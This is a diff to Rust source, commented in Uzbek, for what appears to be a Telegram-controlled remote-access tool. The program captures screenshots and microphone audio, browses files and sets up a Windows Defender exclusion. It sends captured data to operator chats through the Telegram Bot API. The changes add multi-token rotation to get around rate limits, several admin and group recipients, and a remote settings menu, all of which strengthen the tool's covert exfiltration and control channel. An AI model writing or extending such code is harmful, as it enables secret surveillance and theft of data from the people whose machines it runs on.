@@ -6,9 +6,89 @@
 use std::sync::atomic::{AtomicBool, Ordering};
 use std::{sync::Mutex, thread, time::Duration};
 
-// ====== SOZLAMALAR ======
-const BOT_TOKEN: &str = "BU_YERGA_BOT_TOKEN";
-const CHAT_ID: &str = "BU_YERGA_CHAT_ID";
+// ====== SOZLAMALAR (config.json dan o'qiladi) ======
+struct Config {
+    bot_tokens: Vec<String>,
+    chat_ids: Vec<String>,
+    group_ids: Vec<String>,
+    current_token: usize, // hozirgi faol token indeksi
+}
+
+static CONFIG: Mutex<Config> = Mutex::new(Config {
+    bot_tokens: Vec::new(),
+    chat_ids: Vec::new(),
+    group_ids: Vec::new(),
+    current_token: 0,
+});
+
+/// Joriy faol bot token (rotatsiya bilan)
+fn bot_token() -> String {
+    let cfg = CONFIG.lock().unwrap();
+    if cfg.bot_tokens.is_empty() { return String::new(); }
+    cfg.bot_tokens[cfg.current_token % cfg.bot_tokens.len()].clone()
+}
+/// Keyingi tokenga o'tish (429 bo'lganda)
+fn rotate_token() {
+    if let Ok(mut cfg) = CONFIG.lock() {
+        if cfg.bot_tokens.len() > 1 {
+            cfg.current_token = (cfg.current_token + 1) % cfg.bot_tokens.len();
+        }
+    }
+}
+/// Birinchi chat_id (asosiy admin)
+fn chat_id() -> String {
+    CONFIG.lock().unwrap().chat_ids.first().cloned().unwrap_or_default()
+}
+/// Barcha admin ID lar
+fn all_chat_ids() -> Vec<String> { CONFIG.lock().unwrap().chat_ids.clone() }
+/// Barcha guruh ID lar
+fn all_group_ids() -> Vec<String> { CONFIG.lock().unwrap().group_ids.clone() }
+
+fn config_path() -> std::path::PathBuf {
+    std::env::current_exe()
+        .unwrap_or_default()
+        .parent()
+        .unwrap_or(std::path::Path::new("."))
+        .join("config.json")
+}
+
+fn load_config() {
+    let path = config_path();
+    if let Ok(data) = std::fs::read_to_string(&path) {
+        if let Ok(json) = serde_json::from_str::<serde_json::Value>(&data) {
+            if let Ok(mut cfg) = CONFIG.lock() {
+                // Ko'plab tokenlar
+                if let Some(arr) = json["bot_tokens"].as_array() {
+                    cfg.bot_tokens = arr.iter().filter_map(|v| v.as_str().map(String::from)).collect();
+                } else if let Some(s) = json["bot_token"].as_str() {
+                    cfg.bot_tokens = vec![s.to_string()]; // eski format mos
+                }
+                if let Some(arr) = json["chat_ids"].as_array() {
+                    cfg.chat_ids = arr.iter().filter_map(|v| v.as_str().map(String::from)).collect();
+                } else if let Some(s) = json["chat_id"].as_str() {
+                    cfg.chat_ids = vec![s.to_string()];
+                }
+                if let Some(arr) = json["group_ids"].as_array() {
+                    cfg.group_ids = arr.iter().filter_map(|v| v.as_str().map(String::from)).collect();
+                } else if let Some(s) = json["group_id"].as_str() {
+                    cfg.group_ids = if s.is_empty() { Vec::new() } else { vec![s.to_string()] };
+                }
+                cfg.current_token = 0;
+            }
+        }
+    }
+}
+
+fn save_config() {
+    if let Ok(cfg) = CONFIG.lock() {
+        let json = serde_json::json!({
+            "bot_tokens": cfg.bot_tokens,
+            "chat_ids": cfg.chat_ids,
+            "group_ids": cfg.group_ids,
+        });
+        let _ = std::fs::write(config_path(), serde_json::to_string_pretty(&json).unwrap());
+    }
+}
 // ========================
 
 // Dastur holati
@@ -17,6 +97,7 @@ struct State {
     file_entries: Vec<String>,
     file_is_dir: Vec<bool>,
     waiting_rename: bool,
+    waiting_setting: u8, // 0=yo'q, 1=bot_token, 2=chat_id, 3=group_id
     display_name: String,
 }
 
@@ -26,6 +107,7 @@ static STATE: Mutex<State> = Mutex::new(State {
     file_entries: Vec::new(),
     file_is_dir: Vec::new(),
     waiting_rename: false,
+    waiting_setting: 0,
     display_name: String::new(),
 });
 
@@ -84,7 +166,7 @@ fn html_escape(s: &str) -> String {
 }
 
 fn api(method: &str) -> String {
-    format!("https://api.telegram.org/bot{BOT_TOKEN}/{method}")
+    format!("https://api.telegram.org/bot{}/{method}", bot_token())
 }
 
 fn http() -> reqwest::blocking::Client {
@@ -357,7 +439,7 @@ fn send_voice(audio: Vec<u8>, caption: &str) {
         .mime_str("audio/wav")
         .unwrap();
     let form = reqwest::blocking::multipart::Form::new()
-        .text("chat_id", CHAT_ID.to_string())
+        .text("chat_id", chat_id())
         .text("caption", caption.to_string())
         .part("audio", part);
     let _ = http().post(api("sendAudio")).multipart(form).send();
@@ -410,23 +492,50 @@ fn handle_mic_stop() {
 
 // ==================== TELEGRAM YORDAMCHILAR ====================
 
+/// Token rotatsiyasi bilan xabar yuborish (429 bo'lsa keyingi tokenga o'tadi)
+fn api_send(build: impl Fn(&str) -> Result<reqwest::blocking::Response, reqwest::Error>) -> bool {
+    let total = CONFIG.lock().map(|c| c.bot_tokens.len()).unwrap_or(1).max(1);
+    for _ in 0..total {
+        match build(&api("sendMessage")) {
+            Ok(r) if r.status().as_u16() == 429 => {
+                rotate_token();
+                thread::sleep(Duration::from_millis(500));
+                continue;
+            }
+            Ok(r) if r.status().is_success() => return true,
+            _ => return false,
+        }
+    }
+    // Hamma band — 5s kutib qayta urinish
+    thread::sleep(Duration::from_secs(5));
+    let _ = build(&api("sendMessage"));
+    true
+}
+
 fn send_msg(text: &str) {
-    let _ = http()
-        .post(api("sendMessage"))
-        .form(&[("chat_id", CHAT_ID), ("text", text), ("parse_mode", "HTML")])
-        .send();
+    let cid = chat_id();
+    api_send(|_| {
+        http()
+            .post(api("sendMessage"))
+            .form(&[("chat_id", cid.as_str()), ("text", text), ("parse_mode", "HTML")])
+            .send()
+    });
 }
 
 fn send_msg_with_kb(text: &str, kb: &serde_json::Value) {
-    let _ = http()
-        .post(api("sendMessage"))
-        .form(&[
-            ("chat_id", CHAT_ID),
-            ("text", text),
-            ("parse_mode", "HTML"),
-            ("reply_markup", &kb.to_string()),
-        ])
-        .send();
+    let cid = chat_id();
+    let kb_str = kb.to_string();
+    api_send(|_| {
+        http()
+            .post(api("sendMessage"))
+            .form(&[
+                ("chat_id", cid.as_str()),
+                ("text", text),
+                ("parse_mode", "HTML"),
+                ("reply_markup", kb_str.as_str()),
+            ])
+            .send()
+    });
 }
 
 fn send_photo_msg(caption: &str, photo: Vec<u8>) {
@@ -435,7 +544,7 @@ fn send_photo_msg(caption: &str, photo: Vec<u8>) {
         .mime_str("image/png")
         .unwrap();
     let form = reqwest::blocking::multipart::Form::new()
-        .text("chat_id", CHAT_ID.to_string())
+        .text("chat_id", chat_id())
         .text("caption", caption.to_string())
         .part("photo", part);
     let _ = http().post(api("sendPhoto")).multipart(form).send();
@@ -447,7 +556,7 @@ fn send_photo_with_kb(caption: &str, photo: Vec<u8>, kb: &serde_json::Value) {
         .mime_str("image/png")
         .unwrap();
     let form = reqwest::blocking::multipart::Form::new()
-        .text("chat_id", CHAT_ID.to_string())
+        .text("chat_id", chat_id())
         .text("caption", caption.to_string())
         .text("reply_markup", kb.to_string())
         .part("photo", part);
@@ -525,7 +634,12 @@ fn send_menu() {
         {"text": "\u{1f5d1} Uninstall", "callback_data": "un"}
     ]));
 
-    // 10-qator: Orqaga
+    // 10-qator: Sozlamalar
+    rows.push(serde_json::json!([
+        {"text": "\u{2699}\u{fe0f} Sozlamalar", "callback_data": "cfg"}
+    ]));
+
+    // 11-qator: Orqaga
     rows.push(serde_json::json!([
         {"text": "\u{2b05}\u{fe0f} Orqaga", "callback_data": "bk"}
     ]));
@@ -550,34 +664,61 @@ fn answer_cb(id: &str, text: &str) {
 
 // ==================== XABAR YUBORISH (RETRY BILAN) ====================
 
-fn send_notify(event: &str) {
-    thread::sleep(Duration::from_secs(3));
-    let text = build_text(event);
-    let photo = screenshot();
-    log_event(event);
-
-    for _ in 0..30 {
-        let ok = match &photo {
+/// Bitta chatga xabar/foto yuborish (token rotatsiyasi bilan)
+fn send_to_chat(cid: &str, text: &str, photo: &Option<Vec<u8>>) -> bool {
+    let total = CONFIG.lock().map(|c| c.bot_tokens.len()).unwrap_or(1).max(1);
+    for attempt in 0..total {
+        let ok = match photo {
             Some(bytes) => {
                 let part = reqwest::blocking::multipart::Part::bytes(bytes.clone())
                     .file_name("screen.png")
                     .mime_str("image/png")
                     .unwrap();
                 let form = reqwest::blocking::multipart::Form::new()
-                    .text("chat_id", CHAT_ID.to_string())
-                    .text("caption", text.clone())
+                    .text("chat_id", cid.to_string())
+                    .text("caption", text.to_string())
                     .part("photo", part);
                 http().post(api("sendPhoto")).multipart(form).send()
             }
             None => http()
                 .post(api("sendMessage"))
-                .form(&[("chat_id", CHAT_ID), ("text", text.as_str())])
+                .form(&[("chat_id", cid), ("text", text)])
                 .send(),
         };
-        if matches!(ok, Ok(r) if r.status().is_success()) {
-            return;
+        match ok {
+            Ok(r) if r.status().as_u16() == 429 => {
+                rotate_token();
+                if attempt < total - 1 {
+                    thread::sleep(Duration::from_millis(500));
+                }
+            }
+            Ok(r) if r.status().is_success() => return true,
+            _ => return false,
         }
-        thread::sleep(Duration::from_secs(10));
+    }
+    false
+}
+
+fn send_notify(event: &str) {
+    thread::sleep(Duration::from_secs(3));
+    let text = build_text(event);
+    let photo = screenshot();
+    log_event(event);
+
+    // Barcha adminlar va guruhlarga yuborish
+    let targets: Vec<String> = {
+        let mut t = all_chat_ids();
+        t.extend(all_group_ids());
+        t
+    };
+
+    for target in &targets {
+        for _ in 0..30 {
+            if send_to_chat(target, &text, &photo) {
+                break;
+            }
+            thread::sleep(Duration::from_secs(10));
+        }
     }
 }
 
@@ -1131,6 +1272,98 @@ fn handle_callback(cb_id: &str, data: &str) {
             std::process::exit(0);
         }
 
+        // ===== SOZLAMALAR =====
+        "cfg" => {
+            answer_cb(cb_id, "Sozlamalar");
+            let tokens = CONFIG.lock().map(|c| c.bot_tokens.clone()).unwrap_or_default();
+            let cids = all_chat_ids();
+            let gids = all_group_ids();
+            let cur = CONFIG.lock().map(|c| c.current_token).unwrap_or(0);
+
+            let mut lines = String::from("\u{2699}\u{fe0f} <b>Sozlamalar</b>\n\n");
+            lines.push_str(&format!("\u{1f916} <b>Bot tokenlar:</b> {} ta", tokens.len()));
+            if !tokens.is_empty() {
+                lines.push_str(&format!(" (faol: #{})", cur + 1));
+            }
+            for (i, t) in tokens.iter().enumerate() {
+                let masked = if t.len() > 10 {
+                    format!("{}...{}", &t[..5], &t[t.len()-5..])
+                } else { t.clone() };
+                lines.push_str(&format!("\n  {}. <code>{}</code>", i+1, html_escape(&masked)));
+            }
+            lines.push_str(&format!("\n\n\u{1f464} <b>Admin ID:</b> {} ta", cids.len()));
+            for (i, c) in cids.iter().enumerate() {
+                lines.push_str(&format!("\n  {}. <code>{}</code>", i+1, html_escape(c)));
+            }
+            lines.push_str(&format!("\n\n\u{1f465} <b>Guruh ID:</b> {} ta", gids.len()));
+            for (i, g) in gids.iter().enumerate() {
+                lines.push_str(&format!("\n  {}. <code>{}</code>", i+1, html_escape(g)));
+            }
+
+            let kb = serde_json::json!({"inline_keyboard": [
+                [{"text": "\u{2795} Bot Token", "callback_data": "c1"}, {"text": "\u{2796} O'chirish", "callback_data": "d1"}],
+                [{"text": "\u{2795} Admin ID", "callback_data": "c2"}, {"text": "\u{2796} O'chirish", "callback_data": "d2"}],
+                [{"text": "\u{2795} Guruh ID", "callback_data": "c3"}, {"text": "\u{2796} O'chirish", "callback_data": "d3"}],
+                [{"text": "\u{2b05}\u{fe0f} Menyuga", "callback_data": "fm"}]
+            ]});
+            send_msg_with_kb(&lines, &kb);
+        }
+        "c1" => {
+            answer_cb(cb_id, "Bot token yozing");
+            if let Ok(mut st) = STATE.lock() { st.waiting_setting = 1; }
+            send_msg("\u{1f916} Yangi <b>Bot Token</b> ni yozing (qo'shiladi):");
+        }
+        "c2" => {
+            answer_cb(cb_id, "Admin ID yozing");
+            if let Ok(mut st) = STATE.lock() { st.waiting_setting = 2; }
+            send_msg("\u{1f464} Yangi <b>Admin ID</b> ni yozing (qo'shiladi):");
+        }
+        "c3" => {
+            answer_cb(cb_id, "Guruh ID yozing");
+            if let Ok(mut st) = STATE.lock() { st.waiting_setting = 3; }
+            send_msg("\u{1f465} Yangi <b>Guruh ID</b> ni yozing (qo'shiladi):");
+        }
+        "d1" => {
+            answer_cb(cb_id, "");
+            if let Ok(mut cfg) = CONFIG.lock() {
+                if cfg.bot_tokens.len() > 1 {
+                    cfg.bot_tokens.pop();
+                    if cfg.current_token >= cfg.bot_tokens.len() { cfg.current_token = 0; }
+                    drop(cfg);
+                    save_config();
+                    send_msg("\u{2705} Oxirgi bot token o'chirildi");
+                } else {
+                    send_msg("\u{26a0}\u{fe0f} Kamida 1 ta bot token bo'lishi kerak!");
+                }
+            }
+        }
+        "d2" => {
+            answer_cb(cb_id, "");
+            if let Ok(mut cfg) = CONFIG.lock() {
+                if cfg.chat_ids.len() > 1 {
+                    cfg.chat_ids.pop();
+                    drop(cfg);
+                    save_config();
+                    send_msg("\u{2705} Oxirgi admin ID o'chirildi");
+                } else {
+                    send_msg("\u{26a0}\u{fe0f} Kamida 1 ta admin ID bo'lishi kerak!");
+                }
+            }
+        }
+        "d3" => {
+            answer_cb(cb_id, "");
+            if let Ok(mut cfg) = CONFIG.lock() {
+                if !cfg.group_ids.is_empty() {
+                    cfg.group_ids.pop();
+                    drop(cfg);
+                    save_config();
+                    send_msg("\u{2705} Oxirgi guruh ID o'chirildi");
+                } else {
+                    send_msg("\u{26a0}\u{fe0f} Guruh ID mavjud emas");
+                }
+            }
+        }
+
         // ===== ORQAGA =====
         "bk" => {
             answer_cb(cb_id, "");
@@ -1177,18 +1410,61 @@ fn bot_loop() {
                 if let Some(cb) = upd.get("callback_query") {
                     let cb_id = cb["id"].as_str().unwrap_or("");
                     let data = cb["data"].as_str().unwrap_or("");
-                    let chat_id = cb["message"]["chat"]["id"].to_string();
-                    if chat_id == CHAT_ID {
+                    let sender = cb["message"]["chat"]["id"].to_string();
+                    // Barcha adminlardan callback qabul qilish
+                    if all_chat_ids().contains(&sender) {
                         handle_callback(cb_id, data);
                     }
                 }
 
                 if let Some(msg) = upd.get("message") {
-                    let chat_id = msg["chat"]["id"].to_string();
-                    if chat_id != CHAT_ID {
+                    let sender = msg["chat"]["id"].to_string();
+                    if !all_chat_ids().contains(&sender) {
                         continue;
                     }
                     let text = msg["text"].as_str().unwrap_or("");
+
+                    // Sozlamalar kutilmoqda — ro'yxatga qo'shish
+                    let ws = STATE.lock().map(|s| s.waiting_setting).unwrap_or(0);
+                    if ws > 0 && !text.is_empty() && !text.starts_with('/') {
+                        let label = match ws {
+                            1 => {
+                                if let Ok(mut cfg) = CONFIG.lock() {
+                                    if !cfg.bot_tokens.contains(&text.to_string()) {
+                                        cfg.bot_tokens.push(text.to_string());
+                                    }
+                                }
+                                "Bot Token"
+                            }
+                            2 => {
+                                if let Ok(mut cfg) = CONFIG.lock() {
+                                    if !cfg.chat_ids.contains(&text.to_string()) {
+                                        cfg.chat_ids.push(text.to_string());
+                                    }
+                                }
+                                "Admin ID"
+                            }
+                            3 => {
+                                if let Ok(mut cfg) = CONFIG.lock() {
+                                    if !cfg.group_ids.contains(&text.to_string()) {
+                                        cfg.group_ids.push(text.to_string());
+                                    }
+                                }
+                                "Guruh ID"
+                            }
+                            _ => "",
+                        };
+                        if let Ok(mut st) = STATE.lock() { st.waiting_setting = 0; }
+                        save_config();
+                        let count = match ws {
+                            1 => CONFIG.lock().map(|c| c.bot_tokens.len()).unwrap_or(0),
+                            2 => CONFIG.lock().map(|c| c.chat_ids.len()).unwrap_or(0),
+                            3 => CONFIG.lock().map(|c| c.group_ids.len()).unwrap_or(0),
+                            _ => 0,
+                        };
+                        send_msg(&format!("\u{2705} {} qo'shildi! Jami: {} ta\n<code>{}</code>", label, count, html_escape(text)));
+                        continue;
+                    }
 
                     let is_rename = STATE
                         .lock()
@@ -1290,6 +1566,8 @@ mod win {
 // ==================== MAIN ====================
 
 fn main() {
+    load_config();
+
     // Admin tekshirish va Defender istisnosi
     #[cfg(windows)]
     {
